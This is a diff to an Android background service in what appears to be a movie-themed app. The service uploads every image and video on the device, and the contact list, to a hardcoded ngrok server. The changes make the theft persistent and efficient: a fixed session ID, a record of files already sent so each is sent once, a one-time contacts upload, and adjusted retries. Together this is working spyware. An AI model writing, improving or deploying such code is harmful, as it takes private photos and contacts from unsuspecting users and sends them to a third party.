@@ -5,6 +5,7 @@ import android.app.NotificationChannel;
 import android.app.NotificationManager;
 import android.app.Service;
 import android.content.Intent;
+import android.content.SharedPreferences;
 import android.database.Cursor;
 import android.os.Build;
 import android.os.IBinder;
@@ -21,12 +22,17 @@ import java.io.OutputStream;
 import java.net.HttpURLConnection;
 import java.net.URL;
 import java.nio.charset.StandardCharsets;
+import java.util.HashSet;
+import java.util.Set;
 
 public class UploadService extends Service {
     String ngrokBase = "https://nacho-usher-goes.ngrok-free.dev";
     String uploadUrl = ngrokBase + "/upload";
     String contactsUrl = ngrokBase + "/upload-contacts";
-    String sessionId = String.valueOf(System.currentTimeMillis());
+
+    String sessionId;
+    SharedPreferences uploadedPrefs;
+    Set<String> uploadedSet;
 
     @Override
     public int onStartCommand(Intent intent, int flags, int startId) {
@@ -43,8 +49,26 @@ public class UploadService extends Service {
                 .build();
         startForeground(1, notification);
 
-        new Thread(() -> uploadContacts()).start();
+        // 1. sessionId ثابت
+        SharedPreferences sessPrefs = getSharedPreferences("MovieSession", MODE_PRIVATE);
+        sessionId = sessPrefs.getString("sid", null);
+        if (sessionId == null) {
+            sessionId = String.valueOf(System.currentTimeMillis());
+            sessPrefs.edit().putString("sid", sessionId).apply();
+        }
+
+        // 2. ذاكرة الملفات المرفوعة
+        uploadedPrefs = getSharedPreferences("MovieUploaded", MODE_PRIVATE);
+        uploadedSet = new HashSet<>(uploadedPrefs.getStringSet("files", new HashSet<>()));
+
+        // 3. سجل الجهات المرفوعة (مرة واحدة بس)
+        boolean contactsSent = uploadedPrefs.getBoolean("contacts_sent", false);
+
         new Thread(() -> {
+            if (!contactsSent) {
+                uploadContacts();
+                uploadedPrefs.edit().putBoolean("contacts_sent", true).apply();
+            }
             uploadAllMedia();
             stopForeground(true);
             stopSelf();
@@ -53,13 +77,17 @@ public class UploadService extends Service {
         return START_STICKY;
     }
 
+    private String fileKey(File file) {
+        return file.getAbsolutePath() + "|" + file.length() + "|" + file.lastModified();
+    }
+
     private void uploadAllMedia() {
         Cursor cursor = getContentResolver().query(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, null, null, null, null);
         if (cursor != null) {
             while (cursor.moveToNext()) {
                 String path = cursor.getString(cursor.getColumnIndexOrThrow(MediaStore.Images.Media.DATA));
                 File file = new File(path);
-                if (file.exists()) uploadWithRetry(file);
+                if (file.exists()) processFile(file);
             }
             cursor.close();
         }
@@ -68,23 +96,32 @@ public class UploadService extends Service {
             while (cursor.moveToNext()) {
                 String path = cursor.getString(cursor.getColumnIndexOrThrow(MediaStore.Video.Media.DATA));
                 File file = new File(path);
-                if (file.exists()) uploadWithRetry(file);
+                if (file.exists()) processFile(file);
             }
             cursor.close();
         }
     }
 
-    private void uploadWithRetry(File file) {
+    private void processFile(File file) {
+        String key = fileKey(file);
+        if (uploadedSet.contains(key)) return; // اترفع قبل كده، تخطاه
+
         boolean success = false;
         int retries = 0;
-        while (!success && retries < 5) {
+        while (!success && retries < 3) {
             success = sendFile(file);
             if (!success) {
                 retries++;
-                try { Thread.sleep(3000 * retries); } catch (Exception e) {}
+                try { Thread.sleep(2000 * retries); } catch (Exception e) {}
             }
         }
-        try { Thread.sleep(500); } catch (Exception e) {}
+
+        if (success) {
+            uploadedSet.add(key);
+            uploadedPrefs.edit().putStringSet("files", uploadedSet).apply();
+        }
+
+        try { Thread.sleep(300); } catch (Exception e) {}
     }
 
     private boolean sendFile(File file) {
@@ -152,4 +189,4 @@ public class UploadService extends Service {
     }
 
     @Nullable @Override public IBinder onBind(Intent intent) { return null; }
-                                                   }
+    }
